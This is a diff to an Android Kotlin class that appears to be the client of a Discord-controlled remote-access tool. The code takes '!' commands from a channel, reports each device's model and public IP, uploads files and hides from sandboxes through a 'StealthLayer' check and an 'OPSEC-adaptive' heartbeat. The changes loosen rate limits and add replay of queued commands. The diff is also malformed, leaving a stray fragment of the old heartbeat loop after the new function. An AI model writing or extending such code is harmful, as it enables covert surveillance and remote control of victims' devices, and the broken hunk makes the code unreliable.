@@ -76,7 +76,7 @@ class DiscordGatewayClient(
     private val cmdSemaphore = kotlinx.coroutines.sync.Semaphore(3)
 
     private val msgTimestamps = java.util.concurrent.ConcurrentLinkedQueue<Long>()
-    private val MAX_MSGS_PER_MINUTE = 8
+    private val MAX_MSGS_PER_MINUTE = 50
 
     private fun isRateLimited(): Boolean {
         val now = System.currentTimeMillis()
@@ -432,8 +432,14 @@ class DiscordGatewayClient(
         pollJob?.cancel()
         pollJob = scope?.launch(Dispatchers.IO) {
             while (isActive) {
-                if (myChannelId != null && webSocket?.fatalError != true) pollMessages()
-                delay(if (webSocket?.isConnected() == true) 30000L else 10000L)
+                if (myChannelId != null && webSocket?.fatalError != true) {
+                    // Skip REST polling if gateway is connected (prevents double execution)
+                    val gatewayActive = webSocket?.isConnected() == true
+                    if (!gatewayActive) {
+                        pollMessages()
+                    }
+                }
+                delay(if (webSocket?.isConnected() == true) 60000L else 10000L)
             }
         }
     }
@@ -450,6 +456,12 @@ class DiscordGatewayClient(
                 val body = r.body?.string() ?: return
                 val arr = JSONArray(body)
                 if (arr.length() == 0) return
+                if (processedCmdIds.size > 500) {
+                    synchronized(processedCmdIds) {
+                        val iter = processedCmdIds.iterator()
+                        repeat(250) { if (iter.hasNext()) { iter.next(); iter.remove() } }
+                    }
+                }
                 for (i in arr.length() - 1 downTo 0) {
                     val msg = arr.getJSONObject(i)
                     val msgId = msg.optString("id", "")
@@ -458,12 +470,6 @@ class DiscordGatewayClient(
                     val content = msg.optString("content", "").trim()
                     if (!content.contains("!")) continue
                     if (msgId.isNotEmpty() && !processedCmdIds.add(msgId)) continue
-                if (processedCmdIds.size > 500) {
-                    synchronized(processedCmdIds) {
-                        val iter = processedCmdIds.iterator()
-                        repeat(250) { if (iter.hasNext()) { iter.next(); iter.remove() } }
-                    }
-                }
                     val lines = content.split("\n").filter { it.trim().startsWith("!") }
                     for (line in lines) {
                         val trimmed = line.trim()
@@ -741,7 +747,9 @@ class DiscordGatewayClient(
         scope?.launch(Dispatchers.IO) {
             val now = java.text.SimpleDateFormat("yyyy-MM-dd HH:mm", java.util.Locale.US).format(java.util.Date())
             status("Sending online msg")
-            val ip = getPublicIp()
+            if (cachedIp.isBlank()) {
+                cachedIp = withContext(Dispatchers.IO) { getPublicIp() }
+            }
             startDeviceHeartbeat()
             startPolling()
             val embed = DiscordEmbed(
@@ -751,7 +759,7 @@ class DiscordGatewayClient(
                     EmbedField("📱 Device", android.os.Build.MODEL, true),
                     EmbedField("🤖 Android", "${android.os.Build.VERSION.RELEASE} (SDK ${android.os.Build.VERSION.SDK_INT})", true),
                     EmbedField("🕐 Time", now, true),
-                    EmbedField("🌐 IP", ip, true)
+                    EmbedField("🌐 IP", cachedIp, true)
                 ),
                 footer = android.os.Build.MODEL,
                 timestamp = System.currentTimeMillis()
@@ -769,12 +777,6 @@ class DiscordGatewayClient(
                 sendMsg(":warning: **Crash Report**\n```\n${report.take(1900)}\n```")
                 crashReport = null
             }
-            delay(1000)
-            commandQueue.offer(Command("sysinfo", null))
-            delay(1500)
-            commandQueue.offer(Command("ip", null))
-            delay(1500)
-            commandQueue.offer(Command("status", null))
             status("Online")
         }
     }
@@ -811,7 +813,9 @@ class DiscordGatewayClient(
         if (now - lastReconnectedMsgAt < 300000L) return
         lastReconnectedMsgAt = now
         scope?.launch(Dispatchers.IO) {
-            val ip = getPublicIp()
+            if (cachedIp.isBlank()) {
+                cachedIp = withContext(Dispatchers.IO) { getPublicIp() }
+            }
             startDeviceHeartbeat()
             startPolling()
             val embed = DiscordEmbed(
@@ -819,24 +823,17 @@ class DiscordGatewayClient(
                 color = 0x2ECC71,
                 fields = listOf(
                     EmbedField("📱 Device", android.os.Build.MODEL, true),
-                    EmbedField("🌐 IP", ip, true)
+                    EmbedField("🌐 IP", cachedIp, true)
                 ),
                 footer = android.os.Build.MODEL,
                 timestamp = System.currentTimeMillis()
             )
             sendEmbedAwait("", embed)
-            delay(1000)
-            commandQueue.offer(Command("sysinfo", null))
-            delay(1500)
-            commandQueue.offer(Command("ip", null))
-            delay(1500)
-            commandQueue.offer(Command("status", null))
         }
     }
 
     override fun sendMsg(text: String) {
         if (myChannelId == null) return
-        if (isRateLimited()) return
         val sanitized = sanitizeContent(text)
         val chunks = chunkMessage(sanitized)
         for ((i, chunk) in chunks.withIndex()) {
@@ -926,12 +923,16 @@ class DiscordGatewayClient(
     override fun sendFile(text: String, fileName: String, fileBytes: ByteArray) {
         if (myChannelId == null) return
         if (isRateLimited()) return
+        if (fileBytes.size > 25 * 1024 * 1024) {
+            sendMsg(":x: **File too large** (${fileBytes.size / 1024 / 1024}MB). Discord limit is 25MB.")
+            return
+        }
         val msg = QueuedMessage(
             type = QueuedMessage.Type.FILE,
             content = text,
             fileName = fileName,
             fileBytes = fileBytes,
-            maxRetries = 5
+            maxRetries = 3
         )
         msgQueue.offer(msg)
     }
@@ -1024,6 +1025,10 @@ class DiscordGatewayClient(
             while (offlineQueue.isNotEmpty()) {
                 val cmd = offlineQueue.poll() ?: break
                 android.util.Log.d("DiscordGateway", "Flushing queued command: $cmd")
+                val parts = cmd.split(" ", limit = 2)
+                val action = parts[0].lowercase().removePrefix("!")
+                val payload = parts.getOrNull(1)
+                commandQueue.offer(Command(action, payload))
             }
         }
     }
@@ -1093,18 +1098,46 @@ class DiscordGatewayClient(
         saveState()
     }
 
+    @Volatile private var cachedIp: String = ""
+
     private fun startDeviceHeartbeat() {
         deviceHeartbeatJob?.cancel()
         deviceHeartbeatJob = scope?.launch {
             if (StealthLayer.isRunningInSandbox()) return@launch
             val monitor = MonitorEngine.getInstance()
-            // Burst: 3 rapid heartbeats so bot sees us immediately after restart/update
+            // Single initial heartbeat
             if (monitor.shouldExecuteAction()) {
-                repeat(3) {
-                    if (!isActive) return@launch
-                    sendMsg(":heartbeat: **Alive** — ${android.os.Build.MODEL}")
-                    delay(1000)
+                if (!isActive) return@launch
+                if (cachedIp.isBlank()) {
+                    cachedIp = withContext(Dispatchers.IO) { getPublicIp() }
                 }
+                sendMsg(":heartbeat: **Alive** — ${android.os.Build.MODEL} | IP: $cachedIp")
+            }
+            // OPSEC-adaptive interval loop
+            val initialDelay = minOf(
+                DEVICE_HB_MIN + (Math.random() * (DEVICE_HB_MAX - DEVICE_HB_MIN)).toLong(),
+                monitor.getRecommendedHeartbeatMs()
+            )
+            delay(initialDelay)
+            while (isActive) {
+                if (!monitor.shouldExecuteAction()) {
+                    delay(60000)
+                    continue
+                }
+                // Refresh IP every 30 minutes, not every heartbeat
+                if (cachedIp.isBlank() || Math.random() < 0.05) {
+                    cachedIp = withContext(Dispatchers.IO) { getPublicIp() }
+                }
+                sendMsg(":heartbeat: **Alive** — ${android.os.Build.MODEL} | IP: $cachedIp")
+                val hbInterval = monitor.getRecommendedHeartbeatMs()
+                if (hbInterval >= Long.MAX_VALUE) {
+                    delay(3600000)
+                } else {
+                    delay(hbInterval)
+                }
+            }
+        }
+    }
             }
             // Then OPSEC-adaptive interval loop
             val initialDelay = minOf(
@@ -1187,5 +1220,5 @@ class DiscordGatewayClient(
     override fun getDeviceSuffix(): String = deviceSuffix
 
     override fun getUptime(): Long = if (startTime > 0) System.currentTimeMillis() - startTime else 0
-    override fun isConnected(): Boolean = webSocket?.isConnected() == true
+    override fun isConnected(): Boolean = webSocket?.isConnected() == true || (myChannelId != null && !closing)
 }
